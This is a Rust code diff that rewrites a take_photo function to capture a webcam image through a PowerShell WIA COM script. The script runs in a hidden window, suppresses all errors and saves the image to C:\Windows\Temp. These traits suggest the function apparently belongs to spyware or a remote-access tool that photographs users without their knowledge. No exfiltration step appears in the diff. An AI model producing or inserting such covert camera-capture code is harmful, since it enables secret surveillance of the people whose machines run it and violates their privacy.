@@ -1,16 +1,20 @@
-use nokhwa::pixel_format::RgbFormat;
-use nokhwa::utils::{CameraIndex, RequestedFormat, RequestedFormatType};
-use nokhwa::Camera;
-
+// webcam capture via PowerShell WIA COM — no nokhwa, no panic, no crash
 pub fn take_photo() -> Option<String> {
-    let index = CameraIndex::Index(0);
-    let requested = RequestedFormat::new::<RgbFormat>(RequestedFormatType::AbsoluteHighestResolution);
-    let mut camera = Camera::new(index, requested).ok()?;
-    camera.open_stream().ok()?;
-    let frame = camera.frame().ok()?;
-    let decoded = frame.decode_image::<RgbFormat>().ok()?;
+    let ps = r#"try {
+        $mgr = New-Object -ComObject WIA.DeviceManager
+        $dev = $mgr.Devices | Where-Object { $_.Type -eq 1 } | Select-Object -First 1
+        if ($dev) {
+            $item = $dev.Items | Select-Object -First 1
+            $img = $item.Transfer()
+            $img.SaveFile('C:\Windows\Temp\cam.png')
+        }
+    } catch {}"#;
+    let result = std::process::Command::new("powershell")
+        .args(["-NoProfile", "-WindowStyle", "Hidden", "-Command", ps])
+        .output();
     let path = "C:\\Windows\\Temp\\cam.png";
-    decoded.save(path).ok()?;
-    camera.stop_stream().ok();
-    Some(path.to_string())
+    match result {
+        Ok(_) if std::path::Path::new(path).exists() => Some(path.to_string()),
+        _ => None,
+    }
 }
